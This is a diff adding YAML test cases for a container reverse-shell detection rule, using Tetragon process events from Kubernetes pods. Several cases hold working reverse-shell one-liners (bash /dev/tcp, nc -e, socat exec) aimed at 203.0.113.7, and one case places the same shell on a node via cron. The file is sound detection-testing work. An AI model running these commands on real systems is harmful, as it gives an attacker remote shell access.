@@ -1,0 +1,98 @@
+rule: ContainerReverseShellCommand
+cases:
+- name: bash /dev/tcp one-liner fires
+  events:
+  - source: tetragon
+    event_type: process_exec
+    node: k8s-w-03
+    namespace: default
+    pod: web
+    container: app
+    binary: /bin/bash
+    in_init_tree: true
+    message: /bin/bash -c "bash -i >& /dev/tcp/203.0.113.7/4444 0>&1"
+    args: -c "bash -i >& /dev/tcp/203.0.113.7/4444 0>&1"
+  expect:
+  - labels:
+      pod: web
+      binary: /bin/bash
+- name: nc -e fires
+  events:
+  - source: tetragon
+    event_type: process_exec
+    node: k8s-w-03
+    namespace: default
+    pod: web
+    container: app
+    binary: /usr/bin/nc
+    in_init_tree: true
+    message: /usr/bin/nc -e /bin/sh 203.0.113.7 4444
+    args: -e /bin/sh 203.0.113.7 4444
+  expect:
+  - labels:
+      binary: /usr/bin/nc
+- name: socat exec fires
+  events:
+  - source: tetragon
+    event_type: process_exec
+    node: k8s-w-03
+    namespace: default
+    pod: web
+    container: app
+    binary: /usr/bin/socat
+    in_init_tree: true
+    message: /usr/bin/socat tcp:203.0.113.7:4444 exec:/bin/sh,pty,stderr
+    args: tcp:203.0.113.7:4444 exec:/bin/sh,pty,stderr
+  expect:
+  - labels:
+      binary: /usr/bin/socat
+- name: benign shells and nc port checks stay silent
+  events:
+  - source: tetragon
+    event_type: process_exec
+    node: k8s-w-03
+    namespace: defectdojo
+    pod: valkey-0
+    container: app
+    binary: /bin/sh
+    in_init_tree: true
+    message: /bin/sh -c /health/ping_readiness_local.sh 1
+    args: -c /health/ping_readiness_local.sh 1
+  - source: tetragon
+    event_type: process_exec
+    node: k8s-w-03
+    namespace: default
+    pod: web
+    container: app
+    binary: /usr/bin/nc
+    in_init_tree: true
+    message: /usr/bin/nc -zv db 5432
+    args: -zv db 5432
+  - source: tetragon
+    event_type: process_exec
+    node: k8s-w-03
+    namespace: default
+    pod: web
+    container: app
+    binary: /bin/bash
+    in_init_tree: true
+    message: /bin/bash /entrypoint.sh
+    args: /entrypoint.sh
+  expect: []
+- name: the same on a node is left to the host rule
+  events:
+  - args: -c "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"
+    binary: /usr/bin/bash
+    cwd: /
+    event_type: process_exec
+    exec_id: azhzLXctMDU6000029
+    in_init_tree: false
+    message: /usr/bin/bash -c "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"
+    node: k8s-w-05
+    parent_args: -f -P
+    parent_binary: /usr/sbin/cron
+    parent_exec_id: azhzLXctMDU6p00029
+    pid: 40029
+    source: tetragon
+    uid: 0
+  expect: []
